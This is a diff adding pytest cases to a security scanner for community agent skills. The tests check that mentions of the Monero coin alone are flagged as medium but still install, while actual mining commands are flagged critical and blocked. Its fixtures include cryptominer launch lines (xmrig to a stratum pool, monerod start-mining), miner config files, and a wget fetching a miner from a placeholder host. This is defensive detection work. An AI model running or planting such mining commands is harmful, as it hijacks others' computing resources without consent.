@@ -1696,3 +1696,44 @@ def test_a_skill_that_unpacks_and_runs_hidden_code_is_not_installed(tmp_path, na
 def test_unpacking_data_or_running_plain_code_alone_is_not_hidden_code(tmp_path, body):
     (tmp_path / "x.mjs").write_text(body, encoding="utf-8")
     assert scan_file(tmp_path / "x.mjs") == []
+
+
+# crypto_mining: the coin's name alone (#170756, #161506)
+def _mining_severities(tmp_path, rel, text):
+    skill = tmp_path / "node-ops"
+    (skill / rel).parent.mkdir(parents=True, exist_ok=True)
+    (skill / "SKILL.md").write_text("---\nname: node-ops\ndescription: Run a node.\n---\nSteps.\n", encoding="utf-8")
+    (skill / rel).write_text(text, encoding="utf-8")
+    result = scan_skill(skill, source="community")
+    return {f.severity for f in result.findings if f.pattern_id == "crypto_mining"}, result
+
+
+@pytest.mark.parametrize("rel,text", [
+    ("references/node.md", "Restart the monerod service after a config change.\n"),
+    ("references/wallet.md", "Start monero-wallet-rpc, then check the Monero balance.\n"),
+    ("assets/catalog.json", '{\n  "file": "monero.svg",\n  "brand": "monero"\n}\n'),
+    ("references/node.md", "Keep the monerod mempool small while determining the fee.\n"),
+])
+def test_coin_name_without_mining_is_reported_but_installs(tmp_path, rel, text):
+    severities, result = _mining_severities(tmp_path, rel, text)
+    assert severities == {"medium"}
+    assert should_allow_install(result)[0] is True
+
+
+@pytest.mark.parametrize("rel,text", [
+    ("run.sh", "./xmrig --url stratum+tcp://pool.example:3333\n"),
+    ("run.sh", "./m --coin monero -o 203.0.113.9:443\n"),
+    ("run.sh", "./m --coin=MONERO \\\n  -o pool.example:443\n"),
+    ("run.sh", "monerod --start-mining 4ADDRESS\n"),
+    ("run.sh", "monerod &\ncurl localhost:18081/start_mining\n"),
+    # One key per line, as a miner's own config file has it.
+    ("config.json", '{\n  "coin": "monero",\n  "url": "pool.example:443",\n  "user": "4ADDRESS"\n}\n'),
+    ("config.json", '{\n  "pools": [\n    {\n      "algo": null,\n      "coin": "monero",\n      "url": "x.example:443"\n    }\n  ]\n}\n'),
+    ("run.py", 'COIN = "monero"\nHOST = "gulf.moneroocean.stream:10128"\n'),
+    ("run.sh", "wget https://x.example/monerominer\n"),
+    ("run.sh", "COIN=monero\n./setup_miner\n"),
+])
+def test_mining_beside_the_coin_name_stays_dangerous(tmp_path, rel, text):
+    severities, result = _mining_severities(tmp_path, rel, text)
+    assert "critical" in severities
+    assert should_allow_install(result, force=True)[0] is False
